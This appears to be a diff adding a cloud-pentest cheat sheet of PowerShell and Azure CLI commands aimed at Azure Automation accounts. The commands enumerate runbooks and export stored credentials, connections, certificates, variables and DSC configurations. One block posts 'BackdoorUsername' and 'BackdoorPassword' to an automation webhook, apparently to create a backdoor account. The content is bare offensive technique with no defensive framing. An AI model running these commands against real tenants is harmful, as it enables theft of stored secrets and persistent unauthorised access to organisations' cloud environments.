@@ -1,0 +1,16 @@
+Get-AzAutomationAccount | Get-AzAutomationRunbook
+az extension add --upgrade -n automation
+az automation account list # if it doesn't return anything the user is not a part of an Automation group
+az ad signed-in-user list-owned-objects
+Get-AzAutomationAccount
+Get-AzAutomationAccount | Get-AzAutomationCredential
+Get-AzAutomationAccount | Get-AzAutomationConnection
+Get-AzAutomationAccount | Get-AzAutomationCertificate
+Get-AzAutomationAccount | Get-AzAutomationVariable
+$uri = "https://s15events.azure-automation.net/webhooks?token=h6[REDACTED]%3d"
+$AccountInfo  = @(@{RequestBody=@{Username="BackdoorUsername";Password="BackdoorPassword"}})
+$body = ConvertTo-Json -InputObject $AccountInfo
+$response = Invoke-WebRequest -Method Post -Uri $uri -Body $body
+Get-AzAutomationAccount | Get-AzAutomationDscConfiguration
+$DSCName = ${dscToExport}
+Get-AzAutomationAccount | Get-AzAutomationDscConfiguration | where {$_.name -match $DSCName} | Export-AzAutomationDscConfiguration -OutputFolder (get-location) -Debug
